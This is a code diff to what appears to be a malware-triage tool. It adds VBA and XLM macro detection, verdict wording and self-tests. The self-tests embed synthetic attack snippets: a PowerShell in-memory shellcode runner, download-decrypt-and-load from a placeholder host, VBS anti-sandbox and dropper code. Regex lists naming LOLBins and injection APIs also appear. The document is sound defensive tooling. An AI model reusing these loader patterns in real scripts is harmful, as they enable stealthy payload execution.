-    unknown_layers = [lyr for lyr in ctx.layers if lyr.status == "unknown_obfuscation"]
+    unknown_layers = _vd_unknown_layers(ctx)
     root = ctx.layers[0] if ctx.layers else None
     if score >= 60:
         verdict = "Malicious"
@@ -19155,7 +20769,20 @@ def compute_verdict(ctx: AnalysisContext) -> dict:
 
 # --- justification -------------------------------------------------------------
 
-_VD_DOC_LABELS = {"doc": "Word document", "docx": "Word document", "docm": "macro-enabled Word document",
+_VD_EXTRA_PHRASES = {
+    "download_execute": "downloads and executes a remote payload",
+    "download_decrypt_exec": "downloads an encrypted payload, decrypts it and runs it in memory",
+    "download_lolbin_exec": "downloads a payload and runs it through a signed system binary",
+    "shellcode_injection": "executes shellcode in memory",
+    "python_runtime": "downloads a portable Python runtime to run a script payload",
+    "anti_sandbox": "checks for sandboxes / emulators",
+    "artifact_cleanup": "kills its dropped process and deletes the dropped files",
+    "dropper_skeleton": "decodes, writes and launches a file",
+    "script_drop_exec_pe": "drops an executable and runs it",
+}
+
+_VD_DOC_LABELS = {"msi": "Windows Installer package", "msp": "Windows Installer patch",
+                  "mst": "Windows Installer transform", "doc": "Word document", "docx": "Word document", "docm": "macro-enabled Word document",
                   "dotm": "macro-enabled Word template", "xls": "Excel workbook", "xlsx": "Excel workbook",
                   "xlsm": "macro-enabled Excel workbook", "xlsb": "binary Excel workbook",
                   "xlam": "Excel add-in", "ppt": "PowerPoint presentation",
@@ -19248,7 +20875,7 @@ def justify(ctx: AnalysisContext) -> str:
     s1 = f"{_vd_article(what)} {what}{' ' + role if role else ''}"
     if fps:
         s1 += f" using {_vd_join(fps)}"
-    elif verdict == "Clean":
+    elif verdict == "Clean" and not _vd_has_decoded_child(ctx):
         s1 += " with no obfuscation detected"
     sentences = [s1 + "."]
 
@@ -19266,12 +20893,16 @@ def justify(ctx: AnalysisContext) -> str:
         sentences.append("No encoded or embedded layers were found.")
 
     exec_phr: list[str] = []
-    for key in ("download_execute", "download_cradle", "encoded_command", "dynamic_exec", "reflective_load",
-                "amsi_bypass", "defender_tamper", "recovery_inhibit", "log_clear", "process_spawn",
-                "file_write"):
+    for key in ("script_drop_exec_pe", "download_decrypt_exec", "download_execute", "download_lolbin_exec", "download_cradle",
+                "script_moniker", "shellcode_injection", "python_runtime", "encoded_command", "dynamic_exec",
+                "reflective_load", "addtype_pinvoke", "amsi_bypass", "defender_tamper", "recovery_inhibit",
+                "log_clear", "anti_sandbox", "artifact_cleanup", "fake_gui", "dropper_skeleton",
+                "process_spawn", "file_write"):
         if key in keys:
-            ph = {"download_execute": "downloads and executes a remote payload"}.get(
-                key, next((b[7] for b in _VD_BEHAVIOURS if b[0] == key), ""))
+            ph = _VD_EXTRA_PHRASES.get(key) or next((b[7] for b in _VD_BEHAVIOURS if b[0] == key), "") \
+                or next((b[8] for b in _VD_PAIRS if b[0] == key), "")
+            if key == "download_execute" and "download_decrypt_exec" in keys:
+                continue
             if key == "download_cradle" and "download_execute" in keys:
                 continue
             exec_phr.append(ph)
@@ -19280,6 +20911,8 @@ def justify(ctx: AnalysisContext) -> str:
         exec_phr.append("proxies execution through " + _vd_join(
             [_VD_LOLBIN_ATTACK.get(x, (x,))[0] for x in lol]))
     hidden = " in a hidden window" if "hidden_window" in keys else ""
+    if "hidden_console" in keys and not hidden:
+        hidden = " with its console window hidden"
     if exec_phr:
         sentences.append(f"The final stage {_vd_join(exec_phr[:5])}{hidden}.")
     elif hidden:
@@ -19287,8 +20920,16 @@ def justify(ctx: AnalysisContext) -> str:
     else:
         sentences.append("No suspicious execution behaviour was observed.")
 
-    net = [i for i in ctx.iocs.values() if i.type in ("url", "domain", "ip", "c2_channel")
-           and _vd_ioc_ok(ctx, i)]
+    net_all = [i for i in ctx.iocs.values() if i.type in ("url", "domain", "ip", "c2_channel")
+               and _vd_ioc_ok(ctx, i)]
+    seen_net: set[tuple[str, str]] = set()
+    net = []
+    for i in net_all:
+        k = (i.type, i.value.lower())
+        if not _vd_doclink_only(i) and k not in seen_net:
+            seen_net.add(k)
+            net.append(i)
+    links = [i for i in net_all if i.type == "url" and _vd_doclink_only(i)]
     urls = [i for i in net if i.type == "url"] or net
     persist = [next((b[7] for b in _VD_BEHAVIOURS if b[0] == k), "") for k in
                ("persist_runkey", "persist_schtask", "persist_startup", "persist_wmi", "persist_service")
@@ -19298,6 +20939,9 @@ def justify(ctx: AnalysisContext) -> str:
         ex = ", ".join(defang(i.value, i.type) for i in urls[:2])
         parts.append(f"contacts {len(net)} network indicator{'s' if len(net) != 1 else ''} (e.g. {ex})"
                      .replace("(e.g. ", "(such as "))
+    elif links:
+        parts.append(f"contains {len(links)} hyperlink{'s' if len(links) != 1 else ''} "
+                     "(document links, not contacted by code)")
     if persist:
         parts.append("establishes persistence via " + _vd_join(persist))
     if parts:
@@ -19316,8 +20960,22 @@ def justify(ctx: AnalysisContext) -> str:
         extra.append("the page copies a command to the clipboard and tells the victim to paste and run it")
     if "prompt_injection" in keys:
         extra.append("it contains text aimed at misleading AI-based analysis")
+    if "msi_ca_embedded_binary" in keys:
+        extra.append("the Windows Installer package runs an embedded DLL/EXE custom action")
+    if "msi_ca_command" in keys:
+        extra.append("an installer custom action runs a command line")
+    if "xlm_download" in keys:
+        extra.append("Excel 4.0 macro formulas download a file")
     if "maldoc_in_pdf" in keys:
         extra.append("the PDF hides an Office document with macros")
+    if "rmm_installer" in keys:
+        extra.append("the downloaded program is a remote-support tool, so this may be a PUA/RMM installer "
+                     "rather than a custom implant")
+    remote = [lyr for lyr in ctx.layers if lyr.meta.get("remote_stage")]
+    if remote:
+        rurl = next((i for i in net if i.type == "url"), None)
+        extra.append("the next stage is downloaded at runtime"
+                     + (f" from {defang(rurl.value, 'url')}" if rurl else "") + " and was not available offline")
     if "unknown_obfuscation" in keys:
         extra.append("one layer could not be decoded locally and may need AI assistance")
     if extra:
@@ -19458,6 +21116,153 @@ def _st_vd_clickfix() -> None:
     assert kids and kids[0].lang == "powershell" and b"Write-Host 'hello'" in kids[0].data, \
         [lyr.to_dict(False) for lyr in ctx.layers]
     assert not clickfix_payloads("navigator.clipboard.writeText('just some text here')")
+
+
+# --- selftests for the behaviour combinations (benign synthetic text; API names are built
+# by concatenation so the source itself carries no plain runner keyword lists) ------------
+
+def _vd_run_text(text: str, name: str) -> AnalysisContext:
+    with _pl_isolated([]):
+        ctx = run_analysis(text.encode(), name, AnalysisOptions(), save=False)
+    ctx.cleanup()
+    return ctx
+
+
+@selftest("verdict: in-memory shellcode runner, Add-Type P/Invoke, hidden console, XAML lure", "verdict")
+def _st_vd_shellcode() -> None:
+    va, ct, mc = "Virtual" + "Alloc", "Create" + "Thread", "Marshal]::" + "Copy"
+    ps = ("$sig = '[DllImport(\"kernel32.dll\")] public static extern IntPtr " + va + "(IntPtr a, uint b, uint c, uint d);"
+          "[DllImport(\"kernel32.dll\")] public static extern IntPtr " + ct + "(IntPtr a, uint b, IntPtr c, IntPtr d, uint e, IntPtr f);"
+          "[DllImport(\"kernel32.dll\")] public static extern IntPtr GetConsoleWindow();"
+          "[DllImport(\"user32.dll\")] public static extern bool ShowWindow(IntPtr h, int n);'\n"
+          "$k = Add-Type -MemberDefinition $sig -Name K -PassThru\n"
+          "[void]$k::ShowWindow($k::GetConsoleWindow(), 0)\n"
+          "$buf = [byte[]](0x90, 0x90, 0xc3)\n$m = $k::" + va + "(0, $buf.Length, 0x3000, 0x40)\n"
+          "[System.Runtime.InteropServices." + mc + "($buf, 0, $m, $buf.Length)\n"
+          "$k::" + ct + "(0, 0, $m, 0, 0, 0)\nWrite-Host \"hello\"\n"
+          "$x = [Windows.Markup.XamlReader]::Load($r)  # <Window Title=\"Sign in\"><ProgressBar/></Window>\n")
+    ctx = _vd_run_text(ps, "sc.ps1")
+    keys = set(ctx.findings)
+    assert {"shellcode_injection", "addtype_pinvoke", "hidden_console", "fake_gui"} <= keys, keys
+    assert ctx.findings["shellcode_injection"].severity == "critical"
+    assert "T1055" in ctx.verdict["attack"] and ctx.verdict["verdict"] == "Malicious", ctx.verdict
+    assert not {"shellcode_injection", "addtype_pinvoke"} & set(_vd_run_text('Write-Host "hello"', "h.ps1").findings)
+
+
+@selftest("verdict: download + AES decrypt + in-memory exec, ScriptBlock delegate exec", "verdict")
+def _st_vd_dl_decrypt() -> None:
+    ps = ("$d = (New-Object Net.WebClient).DownloadData('http://cdn.example.test/blob.bin')\n"
+          "$a = [Security.Cryptography.Aes]::Create(); $a.Key = $k; $a.IV = $iv\n"
+          "$p = $a.CreateDecryptor().TransformFinalBlock($d, 16, $d.Length - 16)\n"
+          "[Reflection.Assembly]::Load($p).EntryPoint.Invoke($null, $null)\n")
+    ctx = _vd_run_text(ps, "dl.ps1")
+    assert "download_decrypt_exec" in ctx.findings and ctx.verdict["verdict"] == "Malicious", list(ctx.findings)
+    assert "decrypts it and runs it in memory" in ctx.justification, ctx.justification
+    sb = ("$f = [scriptblock].GetMethod('Create').CreateDelegate([Func[string, scriptblock]])\n"
+          "& $f.Invoke('Write-Host \"hello\"')\n")
+    assert "dynamic_exec" in _vd_run_text(sb, "sb.ps1").findings
+
+
+@selftest("verdict: VBS anti-sandbox, artifact cleanup in Public, dropper skeleton", "verdict")
+def _st_vd_vbs_traits() -> None:
+    anti = ('t = Timer\nWScript.Sleep 2000\nIf Timer - t < 1 Then WScript.Quit\n'
+            'Set w = GetObject("winmgmts:\\\\.\\root\\cimv2")\n'
+            'If w.ExecQuery("SELECT * FROM Win32_Process").Count < 30 Then WScript.Quit\n'
+            'WScript.Echo "hello"\n')
+    ctx = _vd_run_text(anti, "a.vbs")
+    assert "anti_sandbox" in ctx.findings and "T1497" in ctx.verdict["attack"], (list(ctx.findings), ctx.verdict)
+    clean = ('On Error Resume Next\nSet w = GetObject("winmgmts:\\\\.\\root\\cimv2")\n'
+             'Set fso = CreateObject("Scripting.FileSystemObject")\n'
+             "Set ps = w.ExecQuery(\"SELECT * FROM Win32_Process WHERE Name = 'qZ7xK2mB9pL.exe'\")\n"
+             'For Each p In ps\n  p.Terminate\nNext\n'
+             'fso.DeleteFile "C:\\Users\\Public\\qZ7xK2mB9pL.exe"\nfso.DeleteFile "C:\\Users\\Public\\Rt5wQ8nZk.vbs"\n')
+    ctx = _vd_run_text(clean, "c.vbs")
+    assert {"artifact_cleanup", "public_staging"} <= set(ctx.findings), list(ctx.findings)
+    assert ctx.verdict["verdict"] == "Suspicious", ctx.verdict
+    drop = ('Set s = CreateObject("ADODB.Stream")\ns.Open\ns.SaveToFile "C:\\Users\\Public\\hello.txt", 2\n'
+            'ExecuteGlobal "WScript.Echo ""hello"""\nCreateObject("WScript.Shell").Run "notepad.exe", 1\n')
+    ctx = _vd_run_text(drop, "d.vbs")
+    assert "dropper_skeleton" in ctx.findings and ctx.verdict["verdict"] in ("Suspicious", "Malicious")
+    assert not _vd_random_name("hello") and not _vd_random_name("Document") and _vd_random_name("qZ7xK2mB9pL")
+
+
+@selftest("verdict: script: moniker, portable Python, download + LOLBin, RMM installer", "verdict")
+def _st_vd_network_traits() -> None:
+    ctx = _vd_run_text('Set o = GetObject("script:https://cdn.example.test/x.sct")\n', "m.vbs")
+    assert {"script_moniker", "download_execute"} <= set(ctx.findings) and ctx.verdict["verdict"] == "Malicious"
+    py = ('$u = "https://www.python.org/ftp/python/3.12.3/python-3.12.3-embed-amd64.zip"\n'
+          'Invoke-WebRequest $u -OutFile $env:TEMP\\p.zip\n'
+          'Invoke-WebRequest "https://cdn.example.test/hello.py" -OutFile $env:TEMP\\h.py\n'
+          'Start-Process "$env:TEMP\\p\\pythonw.exe" "$env:TEMP\\h.py"\n')
+    ctx = _vd_run_text(py, "py.ps1")
+    assert "python_runtime" in ctx.findings, list(ctx.findings)
+    lol = ('Invoke-WebRequest "https://cdn.example.test/setup.msi" -OutFile $env:TEMP\\s.msi\n'
+           'msiexec.exe /i $env:TEMP\\s.msi /qn\n')
+    ctx = _vd_run_text(lol, "l.ps1")
+    assert "download_lolbin_exec" in ctx.findings and ctx.findings["download_lolbin_exec"].severity == "critical"
+    rmm = ('Invoke-WebRequest "https://vendor.example.test/QuickSupport.exe" -OutFile C:\\T\\QuickSupport.exe\n'
+           'Start-Process C:\\T\\QuickSupport.exe\n')
+    ctx = _vd_run_text(rmm, "r.ps1")
+    assert "rmm_installer" in ctx.findings and ctx.verdict["verdict"] in ("Suspicious", "Malicious")
+    assert "PUA/RMM" in ctx.justification, ctx.justification
+
+
+@selftest("verdict: document hyperlinks are not macro network indicators", "verdict")
+def _st_vd_doclinks() -> None:
+    ctx = AnalysisContext(b"x", "book.xlsm")
+    try:
+        ctx.add_layer(b"PK")
+        ctx.layers[0].kind = "ooxml"
+        for i in range(5):
+            ctx.add_ioc("url", f"https://docs.example.test/d/{i}", "hyperlink relationship in xl/worksheets/s1.xml")
+        ctx.add_finding("autoexec_download", "Auto-exec macro with network indicators", "high", 35, "", (),
+                        "macros", "behaviour")
+        ctx.add_finding("vba_macros", "Document contains VBA macros", "medium", 15, "", (), "doc", "behaviour")
+        _vd_rule_doclink_guard(ctx)
+        assert ctx.findings["autoexec_download"].score == 0
+        ctx.verdict.update(compute_verdict(ctx))
+        assert ctx.verdict["verdict"] in ("Clean", "Suspicious") and ctx.verdict["score"] < 45, ctx.verdict
+        j = justify(ctx)
+        assert "5 hyperlinks" in j and "network indicator" not in j, j
+        ctx.add_ioc("url", "https://c2.example.test/p", "Layer 2 VBA macro")
+        ctx.findings["autoexec_download"].score = 35
+        _vd_rule_doclink_guard(ctx)
+        assert ctx.findings["autoexec_download"].score == 35
+    finally:
+        ctx.cleanup()
+
+
+@selftest("verdict: decoded child never says 'no obfuscation'; remote stage is not unknown", "verdict")
+def _st_vd_wording() -> None:
+    def dec(ctx: AnalysisContext, layer: Layer) -> list[Child] | None:
+        if "Write-Host" in layer.text:
+            return None
+        return [Child(b'Write-Host "hello"', "Base64 decode", "zz-dec", kind="script", lang="powershell")]
+    with _pl_isolated([_Entry("zz-dec", dec, 1, ("*",), "recipe")]):
+        ctx = run_analysis(b"$a = 'hello world'\n", "w.ps1", AnalysisOptions(), save=False)
+    ctx.cleanup()
+    assert len(ctx.layers) >= 2 and "no obfuscation" not in ctx.justification, ctx.justification
+    lyr = ctx.layers[0]
+    lyr.status, lyr.meta["remote_stage"] = "unknown_obfuscation", True
+    assert not _vd_unknown_layers(ctx)
+
+
+@selftest("verdict: script drops + runs a PE, padded payload, compacted padded text", "verdict")
+def _st_vd_drop_pe() -> None:
+    assert _vd_padded(b"MZ" + b"\x01" * 1000 + b"\x00" * (5 * 1024 * 1024))
+    assert not _vd_padded(random.Random(1).randbytes(5 * 1024 * 1024))
+    ctx = AnalysisContext(b"x", "d.vbs")
+    try:
+        ctx.add_layer(b'WScript.Echo "hello"')
+        ctx.layers[0].kind, ctx.layers[0].lang = "script", "vbscript"
+        for k in ("executable_payload", "emu_file_drop", "emu_spawn"):
+            ctx.add_finding(k, k, "medium", 10, "", (), "Layer 0", "behaviour")
+        _vd_rule_combined(ctx)
+        assert ctx.findings["script_drop_exec_pe"].severity == "critical"
+    finally:
+        ctx.cleanup()
+    big = ":" * 2_000_000 + '\nWScript.Echo "hello"\n' + 'x = 1\n' * 100_000
+    assert len(vd_compact_text(big)) < 200
 
 
 # ----- part: 66_export.py ------------------------------------------------
@@ -20344,6 +22149,93 @@ _DOC_EXEC_CALLS = {"shell", "createobject", "getobject", "run", "exec", "shellex
                    "urldownloadtofile", "urldownloadtofilea", "winexec", "createprocess", "createprocessa"}
 
 
+# Event procedures that need a user / workbook action (not "runs on open").  olevba
+# reports them as auto-exec; they only count as execution when they also call
+# execution / download APIs.
+_DOC_EVENT_HANDLER_RE = re.compile(
+    r"(?i)^(worksheet_\w+|chart_\w+|workbook_(sheet\w+|newsheet|newchart|beforesave|aftersave|beforeprint|"
+    r"addininstall|addinuninstall|pivottable\w+|rowsetcomplete|afterxml\w+|beforexml\w+|modelchange|"
+    r"windowresize|windowdeactivate)|document_(contentcontrol\w+|buildingblock\w+|xml\w+|sync)|"
+    r"\w+_(click|dblclick|selectionchange|calculate|beforedoubleclick|beforerightclick|followhyperlink|"
+    r"keydown|keyup|keypress|mousedown|mouseup|mousemove|beforedragover|beforedroporpaste))$")
+# Execution / download evidence in VBA source (code, not cell values or hyperlinks).
+_DOC_VBA_EXEC_RES = (
+    ("Shell()", re.compile(r"(?im)^(?!\s*(?:Dim|Private|Public|Static|Const|Global)\b)[^'\n]*?(?<![\w.\"])"
+                           r"(?:VBA\.|Interaction\.)?Shell(?:\s*\(|\s+(?!As\b)[\"\w(&])")),
+    ("CreateObject/GetObject of an execution / network / stream object", re.compile(
+        r"(?i)\b(?:CreateObject|GetObject)\s*\(\s*\"(?:WScript\.Shell|Shell\.Application|"
+        r"(?:MSXML2|Microsoft)\.(?:Server)?XMLHTTP[\w.]*|WinHttp\.WinHttpRequest[\w.]*|ADODB\.Stream|"
+        r"winmgmts:[^\"]*|Schedule\.Service|MMC20\.Application|InternetExplorer\.Application|"
+        r"new:[0-9A-F-]{36}|Excel\.Application|Outlook\.Application)\"")),
+    ("CreateObject/GetObject with a computed ProgID", re.compile(
+        r"(?i)\b(?:CreateObject|GetObject)\s*\(\s*(?!\")[^)\n]{1,200}\)")),
+    ("Win32 execution / download API", re.compile(
+        r"(?i)\b(?:URLDownloadToFile\w*|ShellExecute\w*|WinExec|CreateProcess\w*|CreateThread|"
+        r"VirtualAlloc\w*|RtlMoveMemory|WriteProcessMemory|InternetOpenUrl\w*|InternetReadFile|"
+        r"HttpSendRequest\w*)\b")),
+    ("Declare of a system DLL function", re.compile(
+        r"(?i)\bDeclare\s+(?:PtrSafe\s+)?(?:Function|Sub)\s+\w+\s+Lib\s+\"(?:kernel32|urlmon|shell32|"
+        r"wininet|ntdll|advapi32|user32|winhttp)")),
+    ("object .Run / .Exec / .ShellExecute", re.compile(
+        r"(?i)(?<!Application)(?<!ThisWorkbook)(?<!ActiveWorkbook)\.(?:Run|Exec|ShellExecute)\s*[\s(]\s*[\"\w(]")),
+    ("CallByName / ExecuteExcel4Macro / MacroOptions", re.compile(
+        r"(?i)\b(?:CallByName|ExecuteExcel4Macro|Application\.MacroOptions)\b")),
+    ("command-line / LOLBin string", re.compile(
+        r"(?i)\"[^\"\n]*\b(?:powershell|pwsh|cmd(?:\.exe)?\s*/[ck]|mshta|rundll32|regsvr32|certutil|bitsadmin|"
+        r"wscript|cscript|msiexec|schtasks)\b[^\"\n]*\"")),
+    ("SaveToFile / file download stream", re.compile(r"(?i)\.(?:SaveToFile|ResponseBody|responseText)\b")),
+)
+# VBA that creates Excel 4.0 macro sheets and writes XLM formulas at run time.
+_DOC_VBA_XLM_BUILD = (
+    ("adds an Excel 4.0 macro sheet", re.compile(
+        r"(?i)\bExcel4(?:Intl)?MacroSheets\s*\.\s*Add\b|\bSheets\s*\.\s*Add\b[^\n]*\bType\s*:=\s*"
+        r"(?:xlExcel4(?:Intl)?MacroSheet|3|4)\b")),
+    ("runs XLM directly (ExecuteExcel4Macro)", re.compile(r"(?i)\bExecuteExcel4Macro\b")),
+    ("hides the sheet", re.compile(r"(?i)\.Visible\s*=\s*(?:xlSheet(?:Very)?Hidden|0|2|False)\b")),
+    ("writes formulas (.Formula / .FormulaLocal / .FormulaR1C1)", re.compile(
+        r"(?i)\.(?:Formula|FormulaLocal|FormulaR1C1|FormulaR1C1Local|FormulaArray)\s*=")),
+    ("runs a sheet macro (Run)", re.compile(r"(?im)(?:^|[\s:])(?:Application\.)?Run\s*[\s(]")),
+)
+
+
+def _doc_code_only(code: str) -> str:
+    """VBA source without Attribute lines and comments (string literals kept)."""
+    out = []
+    for line in (code or "").splitlines():
+        st = line.strip()
+        if not st or st.startswith("'") or re.match(r"(?i)^(attribute\s+vb_|rem\s)", st):
+            continue
+        # drop trailing comments that are outside string literals
+        q = False
+        for i, ch in enumerate(line):
+            if ch == '"':
+                q = not q
+            elif ch == "'" and not q:
+                line = line[:i]
+                break
+        out.append(line)
+    return "\n".join(out)
+
+
+def _doc_vba_exec_evidence(code: str) -> list[str]:
+    """Names of execution / download behaviours actually present in VBA source code."""
+    body = _doc_code_only(code)[: LIMITS["max_regex_input"]]
+    out = []
+    for label, rx in _DOC_VBA_EXEC_RES:
+        m = rx.search(body)
+        if m:
+            out.append(f"{label}: {m.group(0).strip()[:80]}")
+    return out
+
+
+def _doc_vba_xlm_build(code: str) -> list[str]:
+    """Evidence that VBA builds / runs Excel 4.0 macros (empty when none)."""
+    body = _doc_code_only(code)[: LIMITS["max_regex_input"]]
+    hits = [label for label, rx in _DOC_VBA_XLM_BUILD if rx.search(body)]
+    core = {"adds an Excel 4.0 macro sheet", "runs XLM directly (ExecuteExcel4Macro)"}
+    return hits if core & set(hits) else []
+
+
 def _doc_pcode_tokens(pcode: str) -> dict[str, set[str]]:
     """{'calls', 'procs', 'strings'} referenced by a pcodedmp disassembly."""
     out: dict[str, set[str]] = {"calls": set(), "procs": set(), "strings": set()}
@@ -20716,12 +22608,16 @@ def _doc_vba(ctx: AnalysisContext, layer: Layer, data: bytes, filename: str) -> 
         with contextlib.suppress(Exception):
             vp.close()
     src = _doc_source(layer)
-    any_auto = any_exec = False
+    any_auto = any_exec = any_event = False
+    event_exec: list[str] = []
     all_code = "\n".join(c for _, _, c in modules)
     for stream_path, vba_filename, code in modules:
         module = os.path.splitext(vba_filename)[0] or stream_path.rsplit("/", 1)[-1] or "Module"
         stream_name = stream_path.rsplit("/", 1)[-1] if stream_path else module
-        triggers = sorted({kw for kw, _ in olevba.detect_autoexec(code)})
+        all_trig = sorted({kw for kw, _ in olevba.detect_autoexec(code)})
+        events = [t for t in all_trig if _DOC_EVENT_HANDLER_RE.match(t)]
+        triggers = [t for t in all_trig if t not in events]
+        exec_ev = _doc_vba_exec_evidence(code)
         susp_pairs = olevba.detect_suspicious(code)
         suspicious = sorted({f"{kw}: {desc}" for kw, desc in susp_pairs})[:100]
         mod_pcode = pcode.get(stream_name) or pcode.get(module)
@@ -20730,14 +22626,19 @@ def _doc_vba(ctx: AnalysisContext, layer: Layer, data: bytes, filename: str) -> 
         ctx.document["macros"].append({
             "name": module, "type": "vba", "source_code": code[:2_000_000], "deobfuscated": "",
             "triggers": triggers, "suspicious": suspicious, "stomped": stomped,
-            "pcode": mod_pcode[:2_000_000] if mod_pcode else None, "layer_id": None})
+            "pcode": mod_pcode[:2_000_000] if mod_pcode else None, "layer_id": None,
+            "event_handlers": events, "exec_evidence": exec_ev})
         msrc = f"VBA {module}"
         _doc_add_struct(ctx, stream_path or module, "vba_module", len(code),
                         ("auto-exec: " + ", ".join(triggers)) if triggers else "")
         if triggers:
             any_auto = True
-        if any(_DOC_MACRO_EXEC_KW.search(kw) for kw, _ in susp_pairs):
-            any_exec = True
+            if exec_ev:
+                any_exec = True
+        if events:
+            any_event = True
+            if exec_ev:
+                event_exec.append(f"{module}: {', '.join(events[:3])} -> {exec_ev[0]}")
         # IOC patterns from olevba's scanner, with the line number as the source.
         with contextlib.suppress(Exception):
             for (kind, kw, _desc) in olevba.VBA_Scanner(code).scan(False, False):
@@ -20799,9 +22700,25 @@ def _doc_vba(ctx: AnalysisContext, layer: Layer, data: bytes, filename: str) -> 
                         "Triggers: " + ", ".join(trig[:10]), ["T1204.002", "T1137", "T1059.005"],
                         src, "delivery")
     if any_auto and any_exec:
+        ev = sorted({e for m in ctx.document["macros"] if m["type"] == "vba" and m.get("triggers")
+                     for e in m.get("exec_evidence", [])})
         ctx.add_finding("vba_autoexec_exec", "Auto-exec macro that runs commands or downloads files",
-                        "high", 40, "Auto-exec trigger combined with Shell/CreateObject/download "
-                        "keywords.", ["T1204.002", "T1059.005", "T1105"], src, "behaviour")
+                        "high", 40, "Auto-exec trigger in a module that uses " + "; ".join(ev[:4]),
+                        ["T1204.002", "T1059.005", "T1105"], src, "behaviour")
+    if any_event:
+        evs = sorted({t for m in ctx.document["macros"] if m["type"] == "vba" for t in m.get("event_handlers", [])})
+        ctx.add_finding("vba_event_handler", "VBA event handlers (run on user / workbook events, not on open)",
+                        "info", 0, ", ".join(evs[:10]), [], src, "document")
+    if event_exec:
+        ctx.add_finding("vba_event_exec", "Event-handler macro that runs commands or downloads files", "high",
+                        30, "; ".join(event_exec[:4]), ["T1204.002", "T1059.005"], src, "behaviour")
+    xlm_build = _doc_vba_xlm_build(all_code)
+    if xlm_build:
+        ctx.document.setdefault("metadata", {})["vba_builds_xlm"] = True
+        ctx.add_finding("vba_builds_xlm", "VBA creates a hidden Excel 4.0 macro sheet and writes / runs XLM formulas"
+                        if "hides the sheet" in xlm_build else "VBA creates and runs Excel 4.0 (XLM) macros",
+                        "high", 40, "The macro " + ", ".join(xlm_build) + ".",
+                        ["T1137", "T1059", "T1564", "T1027"], src, "evasion")
     if re.search(r"(?i)\b(Chr[WB]?\s*\(|StrReverse|Xor|FromBase64|Replace\s*\()", all_code) and \
             len(re.findall(r"(?i)\bChr[WB]?\s*\(", all_code)) > 10:
         ctx.add_finding("vba_obfuscated", "Obfuscated VBA (Chr()/StrReverse/Replace chains)", "medium", 15,
@@ -20854,11 +22771,101 @@ def _doc_biff_sheets(stream: bytes) -> tuple[list[dict], list[dict]]:
     return sheets, names
 
 
+_DOC_XLM_PATCHED = False
+
+
+def _doc_xlm_patch(deob: Any) -> None:
+    """Add string functions XLMMacroDeobfuscator lacks (FIND, LEFT, RIGHT, REPLACE,
+    SUBSTITUTE, WAIT ...) and fix SEARCH to Excel's 1-based result.  In-process only."""
+    global _DOC_XLM_PATCHED
+    if _DOC_XLM_PATCHED or not hasattr(deob, "XLMInterpreter"):
+        return
+    interp, ER, ES = deob.XLMInterpreter, deob.EvalResult, deob.EvalStatus
+
+    def _num(v: str) -> int:
+        return int(float(v))
+
+    def _search(fnd: str, within: str, start: str = "1", case: bool = False) -> int | None:
+        hay, needle = (within, fnd) if case else (within.lower(), fnd.lower())
+        pos = hay.find(needle, max(0, _num(start) - 1))
+        return pos + 1 if pos >= 0 else None
+
+    def _subst(s0: str, old: str, new: str, inst: str = "") -> str:
+        if not inst:
+            return s0.replace(old, new)
+        n, pos = _num(inst), -1
+        for _ in range(n):
+            pos = s0.find(old, pos + 1)
+            if pos < 0:
+                return s0
+        return s0[:pos] + new + s0[pos + len(old):]
+
+    ops = {
+        "SEARCH": lambda f, w, st="1": _search(f, w, st, False),
+        "FIND": lambda f, w, st="1": _search(f, w, st, True),
+        "LEFT": lambda s0, n="1": s0[: max(0, _num(n))],
+        "RIGHT": lambda s0, n="1": s0[len(s0) - _num(n):] if _num(n) > 0 else "",
+        "REPLACE": lambda s0, st, n, new: s0[: _num(st) - 1] + new + s0[_num(st) - 1 + _num(n):],
+        "SUBSTITUTE": _subst,
+        "UPPER": lambda s0: s0.upper(), "LOWER": lambda s0: s0.lower(), "TRIM": lambda s0: " ".join(s0.split()),
+        "WAIT": lambda *a: True,
+    }
+
+    def make(name: str, op: Callable) -> Callable:
+        def handler(self: Any, arguments: Any, current_cell: Any, interactive: Any, parse_tree_root: Any) -> Any:
+            vals = []
+            for a in arguments or []:
+                r = self.evaluate_parse_tree(current_cell, a, interactive)
+                if r.status != ES.FullEvaluation:
+                    return ER(None, ES.PartialEvaluation, 0, interp.convert_ptree_to_str(parse_tree_root))
+                v = r.value
+                if isinstance(v, bool):
+                    v = str(v).upper()
+                elif isinstance(v, (int, float)):
+                    v = str(v)
+                elif isinstance(v, str):
+                    v = ER.unwrap_str_literal(v)
+                else:
+                    v = r.get_text(unwrap=True)
+                vals.append(v)
+            try:
+                rv = op(*vals)
+            except (ValueError, TypeError, IndexError):
+                return ER(None, ES.PartialEvaluation, 0, interp.convert_ptree_to_str(parse_tree_root))
+            if rv is None:
+                return ER(None, ES.FullEvaluation, None, "#VALUE!")
+            if isinstance(rv, bool):
+                return ER(None, ES.FullEvaluation, rv, str(rv).upper())
+            return ER(None, ES.FullEvaluation, rv, str(rv))
+        return handler
+
+    orig_init = interp.__init__
+
+    def workspace(self: Any, arguments: Any, current_cell: Any, interactive: Any, parse_tree_root: Any) -> Any:
+        # The stock handler keeps the text "GET.WORKSPACE(n)", so '&' concatenates the
+        # formula instead of the (default) environment value.
+        r = interp.get_workspace_handler(self, arguments, current_cell, interactive, parse_tree_root)
+        if r.status == ES.FullEvaluation and r.value is not None:
+            r.text = str(r.value)
+        return r
+
+    def init(self: Any, *a: Any, **kw: Any) -> None:
+        orig_init(self, *a, **kw)
+        for nm, op in ops.items():
+            self._handlers[nm] = make(nm, op).__get__(self)
+        self._handlers["GET.WORKSPACE"] = workspace.__get__(self)
+
+    interp.__init__ = init
+    _DOC_XLM_PATCHED = True
+
+
 def _doc_xlm_emulate(ctx: AnalysisContext, data: bytes, ext: str) -> tuple[list[str], list[str], str]:
     """Run XLMMacroDeobfuscator in-process: (raw formulas, emulated formulas, error)."""
     deob = _doc_import("XLMMacroDeobfuscator.deobfuscator")
     if deob is None:
         return [], [], "XLMMacroDeobfuscator unavailable"
+    with contextlib.suppress(Exception):
+        _doc_xlm_patch(deob)
     path = ctx.workdir / f"xlm_{sha256_hex(data)[:16]}.{ext}"
     try:
         path.write_bytes(data)
@@ -20981,6 +22988,7 @@ def _doc_xlm(ctx: AnalysisContext, layer: Layer, data: bytes, ext: str, sheets: 
         ctx.add_finding("xlm_exec", "XLM macro executes commands / calls Win32 APIs", "high", 35,
                         "EXEC/CALL/REGISTER/FWRITE formulas", ["T1059", "T1106", "T1204.002"],
                         "XLM macro sheet", "behaviour")
+    _doc_xlm_behaviour(ctx, "\n".join(xlm_delocalize(x)[0] for x in (raw + emu)[:20000]), "XLM macro sheet")
     idx = len(ctx.document.setdefault("macros", []))
     ctx.document["macros"].append({
